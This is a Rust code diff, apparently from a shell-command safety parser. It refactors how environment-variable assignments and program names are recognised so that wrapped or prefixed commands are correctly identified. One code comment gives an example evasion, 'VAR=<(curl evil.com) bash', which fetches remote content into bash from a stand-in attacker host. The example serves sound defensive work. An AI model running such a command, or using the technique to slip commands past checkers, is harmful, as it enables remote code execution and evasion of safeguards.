@@ -507,7 +507,7 @@ fn is_rtk_command_operand(token: &str) -> bool {
     !token.starts_with('-')
         && !token.starts_with('<')
         && !token.starts_with('>')
-        && !token.contains('=')
+        && !crate::command_facts::wrappers::is_shell_env_assignment(token)
         && !matches!(token, ";" | "&&" | "||" | "|" | "&")
 }
 
@@ -515,7 +515,7 @@ fn rtk_prefix_action(tokens: &[String], index: usize) -> RtkPrefixAction {
     let Some(token) = tokens.get(index) else {
         return RtkPrefixAction::NotRtk;
     };
-    if token.rsplit('/').next().unwrap_or(token) != "rtk" {
+    if crate::command_facts::wrappers::canonical_program_name(token) != "rtk" {
         return RtkPrefixAction::NotRtk;
     }
 
@@ -638,7 +638,7 @@ where
 {
     let is_env = matches!(
         tokens.peek(),
-        Some(token) if token.rsplit('/').next().unwrap_or(token) == "env"
+        Some(token) if crate::command_facts::wrappers::canonical_program_name(token) == "env"
     );
     if !is_env {
         return false;
@@ -646,7 +646,7 @@ where
     tokens.next();
     while tokens
         .peek()
-        .is_some_and(|token| token.contains('=') && !token.starts_with('-'))
+        .is_some_and(|token| crate::command_facts::wrappers::is_shell_env_assignment(token))
     {
         tokens.next();
     }
@@ -1393,7 +1393,8 @@ fn python_stdin_heredoc_segment_status(tokens: &[String]) -> PythonHeredocHeader
         let Some(head) = iter.peek().cloned() else {
             return PythonHeredocHeaderStatus::OtherCommand;
         };
-        let basename = head.rsplit('/').next().unwrap_or(&head);
+        let basename_owned = crate::command_facts::wrappers::canonical_program_name(&head);
+        let basename = basename_owned.as_str();
         if basename == "time" || basename == "command" {
             if transparent_depth >= MAX_TRANSPARENT_PREFIX_DEPTH {
                 return PythonHeredocHeaderStatus::Incomplete;
@@ -1419,7 +1420,7 @@ fn python_stdin_heredoc_segment_status(tokens: &[String]) -> PythonHeredocHeader
                 let Some(option) = iter.peek().cloned() else {
                     return PythonHeredocHeaderStatus::OtherCommand;
                 };
-                if option.contains('=') && !option.starts_with('-') {
+                if crate::command_facts::wrappers::is_shell_env_assignment(&option) {
                     iter.next();
                     continue;
                 }
@@ -2298,7 +2299,7 @@ fn all_command_tokens_depth(command: &str, depth: usize) -> Vec<String> {
             // Momus Fix #3: If this token is an environment variable assignment at command position
             // (e.g. VAR=<(curl evil.com) bash), we must KEEP at_command_position = true so the
             // next token (bash) is extracted as the command head!
-            if at_command_position && t.contains('=') && !t.starts_with('-') {
+            if at_command_position && crate::command_facts::wrappers::is_shell_env_assignment(t) {
                 // keep at_command_position = true
             } else {
                 at_command_position = false;
@@ -2475,8 +2476,8 @@ fn all_command_tokens_depth(command: &str, depth: usize) -> Vec<String> {
                 continue;
             }
 
-            // Environment variable assignments: VAR=val
-            if t.contains('=') && !t.starts_with('-') {
+            // Environment variable assignments: VAR=val (never Zsh `=cmd`; `H844-07`).
+            if crate::command_facts::wrappers::is_shell_env_assignment(t) {
                 i += 1;
                 continue;
             }
